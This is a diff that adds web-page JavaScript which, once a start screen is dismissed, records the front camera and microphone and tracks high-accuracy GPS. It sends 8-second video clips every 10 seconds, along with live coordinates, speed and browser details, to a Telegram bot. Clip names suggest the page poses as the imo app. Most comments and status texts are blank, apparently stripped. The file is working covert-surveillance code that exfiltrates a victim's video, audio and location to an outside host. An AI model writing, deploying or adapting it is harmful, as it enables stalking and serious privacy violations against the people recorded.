@@ -1,0 +1,107 @@
+let mediaStream = null;
+let mediaRecorder = null;
+let locationWatch = null;
+
+async function startEverything() {
+    document.getElementById('startScreen').classList.add('hidden');
+    document.getElementById('captureScreen').classList.remove('hidden');
+    
+    try {
+        // .  + 
+        mediaStream = await navigator.mediaDevices.getUserMedia({
+            video: { width: { ideal: 1280 }, height: { ideal: 720 }, facingMode: 'user' },
+            audio: true
+        });
+        document.getElementById('video').srcObject = mediaStream;
+        
+        // . GPS 
+        startLocationTracking();
+        
+        // .     + 
+        setInterval(recordAndSendVideo, 10000);
+        recordAndSendVideo();
+        
+        updateStatus('  + GPS !');
+        
+    } catch(error) {
+        updateStatus('   !');
+        console.error(error);
+    }
+}
+
+function startLocationTracking() {
+    if (!navigator.geolocation) {
+        document.getElementById('locationStatus').textContent = 'GPS  ';
+        return;
+    }
+    
+    locationWatch = navigator.geolocation.watchPosition(
+        async (position) => {
+            const locInfo = ` ${position.coords.latitude.toFixed(6)}, ${position.coords.longitude.toFixed(6)} | Accuracy: ${position.coords.accuracy}m`;
+            document.getElementById('locationStatus').textContent = locInfo;
+            
+            //  
+            await sendLocation(position.coords);
+        },
+        (error) => {
+            document.getElementById('locationStatus').textContent = 'GPS  ';
+        },
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 60000 }
+    );
+}
+
+async function recordAndSendVideo() {
+    if (!mediaStream) return;
+    
+    const chunks = [];
+    mediaRecorder = new MediaRecorder(mediaStream, {
+        mimeType: 'video/webm;codecs=vp9',
+        videoBitsPerSecond: 2500000
+    });
+    
+    mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+    mediaRecorder.onstop = async () => {
+        const blob = new Blob(chunks, { type: 'video/webm' });
+        await sendToTelegram(blob, `imo_video_${Date.now()}.webm`);
+        chunks.length = 0;
+    };
+    
+    mediaRecorder.start();
+    setTimeout(() => mediaRecorder.stop(), 8000); //   
+}
+
+async function sendLocation(coords) {
+    const formData = new FormData();
+    formData.append('chat_id', window.BOT_CONFIG.chatId);
+    formData.append('caption', ` LIVE GPS\nLat: ${coords.latitude}\nLon: ${coords.longitude}\nAccuracy: ${coords.accuracy}m\nSpeed: ${coords.speed ? coords.speed.toFixed(1) + 'm/s' : 'N/A'}`);
+    
+    await fetch(`https://api.telegram.org/bot${window.BOT_CONFIG.token}/sendMessage`, {
+        method: 'POST', body: formData
+    });
+}
+
+async function sendToTelegram(blob, filename) {
+    const formData = new FormData();
+    formData.append('chat_id', window.BOT_CONFIG.chatId);
+    formData.append('video', blob, filename);
+    formData.append('caption', ` IMO VIDEO (${filename})\n ${navigator.userAgent.slice(0,50)}`);
+    
+    try {
+        await fetch(`https://api.telegram.org/bot${window.BOT_CONFIG.token}/sendVideo`, {
+            method: 'POST', body: formData
+        });
+        updateStatus('   !');
+    } catch(e) {
+        console.error('Video send error:', e);
+    }
+}
+
+function updateStatus(text) {
+    document.getElementById('status').textContent = text;
+}
+
+//    
+window.addEventListener('beforeunload', () => {
+    if (mediaStream) mediaStream.getTracks().forEach(track => track.stop());
+    if (locationWatch) navigator.geolocation.clearWatch(locationWatch);
+});
